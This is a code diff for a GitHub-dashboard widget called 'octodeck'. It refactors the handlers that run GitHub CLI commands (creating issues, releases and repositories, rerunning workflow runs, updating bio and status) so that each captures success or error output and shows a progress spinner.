+        } else if verb == "pin" {
+          let v = trim(arg)
+          if match(v, "^[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+$") == null || contains(v, "..") {
+            warn = str.badRepo
+          } else if !any(watch, w => lower(w) == lower(v)) && len(watch) >= 12 {
+            warn = str.watchFull
+          } else {
+            if !any(watch, w => lower(w) == lower(v)) { watch = watch + [v] }
+            addRepo = ""
             outLabel = str.done
-            out = str.commenting
-            draft = ""
-            sheet = ""
-            ctxThread = ""
+            out = str.repoPinned
             refresh()
             haptic("light")
           }
-        } else if !repoOk || !ctxNumOk {
-          warn = str.badSelection
-        } else if trim(draft) == "" {
-          warn = str.needComment
-        } else {
-          run("gh issue comment -R ${sh(ctxRepo)} ${sh(ctxNum)} -b ${sh(trim(draft))} >/dev/null 2>&1")
+        } else if verb == "unpin" {
+          let v = trim(arg)
+          watch = watch.filter(w => lower(w) != lower(v))
           outLabel = str.done
-          out = str.commenting
-          draft = ""
-          sheet = ""
-          ctxThread = ""
+          out = str.repoUnpinned
           refresh()
           haptic("light")
-        }
-      } else if verb == "resolve" || verb == "unresolve" {
-        let tid = trim(arg)
-        if match(tid, "^[A-Za-z0-9_+/=-]{4,200}$") == null {
-          warn = str.badSelection
-        } else {
-          if verb == "resolve" {
-            run("gh api graphql -f query='mutation($id:ID!){resolveReviewThread(input:{threadId:$id}){thread{isResolved}}}' -F id=${sh(tid)} >/dev/null 2>&1")
-            out = str.threadResolvedMsg
+        } else if verb == "newissue" {
+          if !repoOk {
+            warn = str.badSelection
+          } else if trim(draft) == "" {
+            warn = str.needTitle
           } else {
-            run("gh api graphql -f query='mutation($id:ID!){unresolveReviewThread(input:{threadId:$id}){thread{isResolved}}}' -F id=${sh(tid)} >/dev/null 2>&1")
-            out = str.threadReopenedMsg
+            actClose = true
+            actAddPin = ""
+            actMsg = str.creatingIssue
+            actRunning = true
+            actRes = "pending"
+            actRes = run("o=$(gh issue create -R ${sh(ctxRepo)} -t ${sh(trim(draft))} -b ${sh(trim(draft2))} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
           }
-          outLabel = str.done
-          refresh()
-          haptic("light")
-        }
-      } else if verb == "approve" || verb == "changes" {
-        let body = trim(draft)
-        if !repoOk || !ctxNumOk {
-          warn = str.badSelection
-        } else if verb == "changes" && body == "" {
-          warn = str.needBody
-        } else {
-          if verb == "approve" {
-            if body == "" {
-              run("gh pr review -R ${sh(ctxRepo)} ${sh(ctxNum)} --approve >/dev/null 2>&1")
-            } else {
-              run("gh pr review -R ${sh(ctxRepo)} ${sh(ctxNum)} --approve -b ${sh(body)} >/dev/null 2>&1")
-            }
-            out = str.approving
+        } else if verb == "newrelease" {
+          let relTag = trim(draft)
+          let relTitle = trim(draft2)
+          let relNotes = trim(draft3)
+          if !repoOk {
+            warn = str.badSelection
+          } else if match(relTag, "^[A-Za-z0-9._/-]+$") == null || contains(relTag, "..") {
+            warn = str.needTag
           } else {
-            run("gh pr review -R ${sh(ctxRepo)} ${sh(ctxNum)} --request-changes -b ${sh(body)} >/dev/null 2>&1")
-            out = str.requesting
-          }
-          outLabel = str.done
-          draft = ""
-          sheet = ""
-          refresh()
-          haptic("light")
-        }
-      } else if verb == "close" || verb == "reopen" {
-        let cp = split(arg, ":")
-        let ck = cp[0] ?? ""
-        let cr = cp[1] ?? ""
-        let cn = cp[2] ?? ""
-        let crOk = match(cr, "^[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+$") != null && !contains(cr, "..")
-        let cnOk = match(cn, "^[0-9]+$") != null && cn != "0"
-        if (ck != "pr" && ck != "issue") || !crOk || !cnOk {
-          warn = str.badSelection
-        } else {
-          if ck == "pr" {
-            if verb == "close" {
-              run("gh pr close -R ${sh(cr)} ${sh(cn)} >/dev/null 2>&1")
+            let relTitleFinal = relTitle != "" ? relTitle : relTag
+            actClose = true
+            actAddPin = ""
+            actMsg = str.creatingRelease
+            actRunning = true
+            actRes = "pending"
+            if relNotes != "" {
+              actRes = run("o=$(gh release create ${sh(relTag)} -R ${sh(ctxRepo)} -t ${sh(relTitleFinal)} -n ${sh(relNotes)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            } else if relTitle != "" {
+              actRes = run("o=$(gh release create ${sh(relTag)} -R ${sh(ctxRepo)} -t ${sh(relTitle)} --generate-notes 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
             } else {
-              run("gh pr reopen -R ${sh(cr)} ${sh(cn)} >/dev/null 2>&1")
-            }
-          } else {
-            if verb == "close" {
-              run("gh issue close -R ${sh(cr)} ${sh(cn)} >/dev/null 2>&1")
-            } else {
-              run("gh issue reopen -R ${sh(cr)} ${sh(cn)} >/dev/null 2>&1")
+              actRes = run("o=$(gh release create ${sh(relTag)} -R ${sh(ctxRepo)} --generate-notes 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
             }
           }
-          outLabel = str.done
-          out = verb == "close" ? str.closing : str.reopening
+        } else if verb == "rerun" {
+          if !argRepoOk || !numOk {
+            warn = str.badSelection
+          } else {
+            actClose = true
+            actAddPin = ""
+            actMsg = str.rerunning
+            actRunning = true
+            actRes = "pending"
+            if aExtra == "all" {
+              actRes = run("o=$(gh run rerun -R ${sh(aRepo)} ${sh(aNum)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            } else {
+              actRes = run("o=$(gh run rerun -R ${sh(aRepo)} ${sh(aNum)} --failed 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            }
+          }
+        } else if verb == "newrepo" {
+          let name = trim(draft)
+          if match(name, "^[A-Za-z0-9_.-]+$") == null || contains(name, "..") {
+            warn = str.needRepoName
+          } else {
+            let login = D.login ?? ""
+            actClose = true
+            actAddPin = login != "" ? login + "/" + name : ""
+            actMsg = str.creatingRepo
+            actRunning = true
+            actRes = "pending"
+            if newPrivate {
+              actRes = run("o=$(gh repo create ${sh(name)} --private --add-readme -d ${sh(trim(draft2))} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            } else {
+              actRes = run("o=$(gh repo create ${sh(name)} --public --add-readme -d ${sh(trim(draft2))} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            }
+          }
+        } else if verb == "bio" {
+          actClose = true
+          actAddPin = ""
+          actMsg = str.bioSaved
+          actRunning = true
+          actRes = "pending"
+          actRes = run("o=$(gh api -X PATCH user -f bio=${sh(trim(draft))} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+        } else if verb == "status" {
+          let msg = trim(draft)
+          let emo = trim(draft2)
+          if msg == "" && emo != "" {
+            warn = str.needStatus
+          } else {
+            actClose = true
+            actAddPin = ""
+            actMsg = str.statusSaved
+            actRunning = true
+            actRes = "pending"
+            if msg == "" {
+              actRes = run("o=$(gh api graphql -f query='mutation{changeUserStatus(input:{}){status{message emoji}}}' 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            } else {
+              actRes = run("o=$(gh api graphql -f query='mutation($m:String!,$e:String!){changeUserStatus(input:{message:$m,emoji:$e}){status{message emoji}}}' -f m=${sh(msg)} -f e=${sh(emo)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            }
+          }
+        } else if verb == "logout" {
+          terminal("gh auth logout", "GitHub")
           confirm = ""
           confirmLabel = ""
           refresh()
           haptic("light")
-        }
-      } else if verb == "merge" {
-        if !argRepoOk || !numOk {
-          warn = str.badSelection
         } else {
-          run("gh pr merge -R ${sh(aRepo)} ${sh(aNum)} --squash >/dev/null 2>&1")
-          outLabel = str.done
-          out = str.merging
-          refresh()
-          haptic("light")
+          warn = str.unknownAction
         }
-      } else if verb == "star" || verb == "unstar" {
-        if !argRepoOk {
-          warn = str.invalidRepo
-        } else {
-          if verb == "star" {
-            run("gh api -X PUT user/starred/${sh(arg)} >/dev/null 2>&1")
-            out = str.starring
-          } else {
-            run("gh api -X DELETE user/starred/${sh(arg)} >/dev/null 2>&1")
-            out = str.unstarring
-          }
-          outLabel = str.done
-          refresh()
-          haptic("light")
-        }
-      } else if verb == "watch" || verb == "unwatch" {
-        if !argRepoOk {
-          warn = str.invalidRepo
-        } else {
-          if verb == "watch" {
-            run("gh api -X PUT repos/${sh(arg)}/subscription -f subscribed=true -f ignored=false >/dev/null 2>&1")
-            out = str.watching
-          } else {
-            run("gh api -X DELETE repos/${sh(arg)}/subscription >/dev/null 2>&1")
-            out = str.unwatching
-          }
-          outLabel = str.done
-          refresh()
-          haptic("light")
-        }
-      } else if verb == "pin" {
-        let v = trim(arg)
-        if match(v, "^[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+$") == null || contains(v, "..") {
-          warn = str.badRepo
-        } else if !any(watch, w => lower(w) == lower(v)) && len(watch) >= 12 {
-          warn = str.watchFull
-        } else {
-          if !any(watch, w => lower(w) == lower(v)) { watch = watch + [v] }
-          addRepo = ""
-          outLabel = str.done
-          out = str.repoPinned
-          refresh()
-          haptic("light")
-        }
-      } else if verb == "unpin" {
-        let v = trim(arg)
-        watch = watch.filter(w => lower(w) != lower(v))
+      }
+      act = ""
+    }
+  }
+
+  on actRes {
+    let v = value ?? ""
+    if actRunning && v != "pending" {
+      if startsWith(v, "OCTO_OK") {
         outLabel = str.done
-        out = str.repoUnpinned
-        refresh()
-        haptic("light")
-      } else if verb == "newissue" {
-        if !repoOk {
-          warn = str.badSelection
-        } else if trim(draft) == "" {
-          warn = str.needTitle
-        } else {
-          run("gh issue create -R ${sh(ctxRepo)} -t ${sh(trim(draft))} -b ${sh(trim(draft2))} >/dev/null 2>&1")
-          outLabel = str.done
-          out = str.creatingIssue
-          draft = ""
-          draft2 = ""
-          sheet = ""
-          refresh()
-          haptic("light")
-        }
-      } else if verb == "newrelease" {
-        let relTag = trim(draft)
-        let relTitle = trim(draft2)
-        let relNotes = trim(draft3)
-        if !repoOk {
-          warn = str.badSelection
-        } else if match(relTag, "^[A-Za-z0-9._/-]+$") == null || contains(relTag, "..") {
-          warn = str.needTag
-        } else {
-          let relTitleFinal = relTitle != "" ? relTitle : relTag
-          if relNotes != "" {
-            run("gh release create ${sh(relTag)} -R ${sh(ctxRepo)} -t ${sh(relTitleFinal)} -n ${sh(relNotes)} >/dev/null 2>&1")
-          } else if relTitle != "" {
-            run("gh release create ${sh(relTag)} -R ${sh(ctxRepo)} -t ${sh(relTitle)} --generate-notes >/dev/null 2>&1")
-          } else {
-            run("gh release create ${sh(relTag)} -R ${sh(ctxRepo)} --generate-notes >/dev/null 2>&1")
-          }
-          outLabel = str.done
-          out = str.creatingRelease
+        out = actMsg
+        warn = ""
+        if actClose {
           draft = ""
           draft2 = ""
           draft3 = ""
           sheet = ""
-          refresh()
-          haptic("light")
+          confirm = ""
+          confirmLabel = ""
+          ctxThread = ""
         }
-      } else if verb == "rerun" {
-        if !argRepoOk || !numOk {
-          warn = str.badSelection
-        } else {
-          if aExtra == "all" {
-            run("gh run rerun -R ${sh(aRepo)} ${sh(aNum)} >/dev/null 2>&1")
-          } else {
-            run("gh run rerun -R ${sh(aRepo)} ${sh(aNum)} --failed >/dev/null 2>&1")
-          }
-          outLabel = str.done
-          out = str.rerunning
-          refresh()
-          haptic("light")
+        if actAddPin != "" && len(watch) < 12 && !any(watch, w => lower(w) == lower(actAddPin)) {
+          watch = watch + [actAddPin]
         }
-      } else if verb == "newrepo" {
-        let name = trim(draft)
-        if match(name, "^[A-Za-z0-9_.-]+$") == null || contains(name, "..") {
-          warn = str.needRepoName
-        } else {
-          if newPrivate {
-            run("gh repo create ${sh(name)} --private --add-readme -d ${sh(trim(draft2))} >/dev/null 2>&1")
-          } else {
-            run("gh repo create ${sh(name)} --public --add-readme -d ${sh(trim(draft2))} >/dev/null 2>&1")
-          }
-          let login = D.login ?? ""
-          if login != "" && len(watch) < 12 {
-            let full = login + "/" + name
-            if !any(watch, w => lower(w) == lower(full)) { watch = watch + [full] }
-          }
-          draft = ""
-          draft2 = ""
-          sheet = ""
-          outLabel = str.done
-          out = str.creatingRepo
-          refresh()
-          haptic("light")
-        }
-      } else if verb == "bio" {
-        run("gh api -X PATCH user -f bio=${sh(trim(draft))} >/dev/null 2>&1")
-        draft = ""
-        sheet = ""
-        outLabel = str.done
-        out = str.bioSaved
-        refresh()
-        haptic("light")
-      } else if verb == "status" {
-        let msg = trim(draft)
-        let emo = trim(draft2)
-        if msg == "" && emo != "" {
-          warn = str.needStatus
-        } else {
-          if msg == "" {
-            run("gh api graphql -f query='mutation{changeUserStatus(input:{}){status{message emoji}}}' >/dev/null 2>&1")
-          } else {
-            run("gh api graphql -f query='mutation($m:String!,$e:String!){changeUserStatus(input:{message:$m,emoji:$e}){status{message emoji}}}' -f m=${sh(msg)} -f e=${sh(emo)} >/dev/null 2>&1")
-          }
-          draft = ""
-          draft2 = ""
-          sheet = ""
-          outLabel = str.done
-          out = str.statusSaved
-          refresh()
-          haptic("light")
-        }
-      } else if verb == "logout" {
-        terminal("gh auth logout", "GitHub")
         refresh()
         haptic("light")
       } else {
-        warn = str.unknownAction
+        let msg = startsWith(v, "OCTO_ERR") ? trim(sub(v, 9, len(v))) : ""
+        warn = msg != "" ? msg : str.connectError
+        out = ""
+        outLabel = ""
       }
-      act = ""
+      actRunning = false
+      actMsg = ""
+      actClose = false
+      actAddPin = ""
     }
   }
 
@@ -2986,7 +3332,9 @@ widget "octodeck" {
             SettingsView {}
           }
         }
-        if warn != "" {
+        if actRunning {
+          Notice { text: str.working; tint: uiAccent; glyphKind: "spinner" }
+        } else if warn != "" {
           Row {
             fill: width
             gap: 8
